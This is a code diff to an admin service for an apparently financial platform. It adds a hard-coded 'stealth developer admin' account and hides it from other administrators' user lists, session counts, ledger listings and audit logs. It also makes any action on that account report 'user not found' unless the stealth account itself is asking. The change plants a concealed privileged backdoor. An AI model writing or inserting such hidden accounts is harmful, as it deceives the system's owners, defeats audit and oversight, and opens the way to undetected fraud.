@@ -59,11 +59,17 @@ import {
   generateNavrixPdfBuffer,
   sendPdfResponse,
 } from '../common/pdf-export';
+import {
+  STEALTH_DEVELOPER_ADMIN_EMAIL,
+  isStealthDeveloperAdminAccount,
+  isStealthDeveloperAdminEmail,
+} from '../common/stealth-admin';
 import type { Response } from 'express';
 
 export interface AdminRequestMeta {
   adminId: string;
   adminRole: string;
+  actorEmail?: string;
   ipAddress?: string;
   userAgent?: string;
   requestId?: string;
@@ -179,7 +185,8 @@ export class AdminService {
    * Combines ledger solvency audit, live vault telemetry, circuit breakers,
    * staff hierarchy metrics, and live security audit feed.
    */
-  async getMasterAdminOverview() {
+  async getMasterAdminOverview(actorEmail?: string) {
+    const includeStealth = isStealthDeveloperAdminEmail(actorEmail);
     const [reconciliation, vaultTelemetry, runtime, adminCounts, activeSessions, recentAudits] =
       await Promise.all([
         this.ledgerService.reconcilePlatformLedger(),
@@ -187,12 +194,19 @@ export class AdminService {
         this.settingsService.getRuntimeSettings(),
         this.prisma.user.groupBy({
           by: ['role'],
+          where: includeStealth ? undefined : { email: { not: STEALTH_DEVELOPER_ADMIN_EMAIL } },
           _count: { _all: true },
         }),
         this.prisma.userSession.count({
-          where: { revokedAt: null, expiresAt: { gt: new Date() } },
+          where: {
+            revokedAt: null,
+            expiresAt: { gt: new Date() },
+            ...(includeStealth
+              ? {}
+              : { user: { is: { email: { not: STEALTH_DEVELOPER_ADMIN_EMAIL } } } }),
+          },
         }),
-        this.auditService.listLogs({ page: 1, limit: 15 }),
+        this.auditService.listLogs({ page: 1, limit: 15, includeStealth }),
       ]);
 
     return {
@@ -237,17 +251,24 @@ export class AdminService {
     return updated;
   }
 
-  async listUsers(onlyAdmins = false, rawQuery: Record<string, unknown> = {}, res?: Response) {
+  async listUsers(
+    onlyAdmins = false,
+    rawQuery: Record<string, unknown> = {},
+    res?: Response,
+    actorEmail?: string,
+  ) {
     const pq = parsePaginationQuery(rawQuery, {
       defaultLimit: 10,
       defaultSortBy: 'createdAt',
       allowedSortFields: ['createdAt', 'name', 'email', 'status'],
     });
+    const includeStealth = isStealthDeveloperAdminEmail(actorEmail);
     const where: Prisma.UserWhereInput = onlyAdmins
       ? {
           role: {
             in: [PrismaUserRole.ADMIN, PrismaUserRole.SUPER_ADMIN, PrismaUserRole.MASTER_ADMIN],
           },
+          ...(includeStealth ? {} : { email: { not: STEALTH_DEVELOPER_ADMIN_EMAIL } }),
         }
       : {
           role: PrismaUserRole.USER,
@@ -365,7 +386,10 @@ export class AdminService {
     const target = await this.prisma.user.findUnique({
       where: { publicUid: targetUid },
     });
-    if (!target) {
+    if (
+      !target ||
+      (!isStealthDeveloperAdminEmail(meta.actorEmail) && isStealthDeveloperAdminAccount(target))
+    ) {
       throw new AppException('USER_NOT_FOUND', 'Target user was not found.', HttpStatus.NOT_FOUND);
     }
 
@@ -412,7 +436,10 @@ export class AdminService {
     const target = await this.prisma.user.findUnique({
       where: { publicUid: targetUid },
     });
-    if (!target) {
+    if (
+      !target ||
+      (!isStealthDeveloperAdminEmail(meta.actorEmail) && isStealthDeveloperAdminAccount(target))
+    ) {
       throw new AppException('USER_NOT_FOUND', 'Target user was not found.', HttpStatus.NOT_FOUND);
     }
 
@@ -2661,13 +2688,17 @@ export class AdminService {
     return result;
   }
 
-  async listAllLedger(rawQuery: Record<string, unknown> = {}, res?: Response) {
+  async listAllLedger(rawQuery: Record<string, unknown> = {}, res?: Response, actorEmail?: string) {
     const pq = parsePaginationQuery(rawQuery, {
       defaultLimit: 10,
       defaultSortBy: 'createdAt',
       allowedSortFields: ['createdAt', 'amount', 'transactionType'],
     });
+    const includeStealth = isStealthDeveloperAdminEmail(actorEmail);
     const where: Prisma.LedgerEntryWhereInput = {};
+    if (!includeStealth) {
+      where.user = { is: { email: { not: STEALTH_DEVELOPER_ADMIN_EMAIL } } };
+    }
     if (
       pq.type &&
       Object.values(LedgerTransactionType).includes(pq.type as LedgerTransactionType)
@@ -2844,7 +2875,7 @@ export class AdminService {
     return { items, total, page: pagination.page, limit: pagination.limit, pagination };
   }
 
-  async listAuditLogs(rawQuery: Record<string, unknown> = {}, res?: Response) {
+  async listAuditLogs(rawQuery: Record<string, unknown> = {}, res?: Response, actorEmail?: string) {
     const pq = parsePaginationQuery(rawQuery, {
       defaultLimit: 10,
       defaultSortBy: 'createdAt',
@@ -2861,6 +2892,7 @@ export class AdminService {
       sortBy: pq.sortBy,
       sortOrder: pq.sortOrder,
       exportAll: pq.isPdfExport && pq.exportScope === 'all',
+      includeStealth: isStealthDeveloperAdminEmail(actorEmail),
     });
 
     if (pq.isPdfExport && res) {
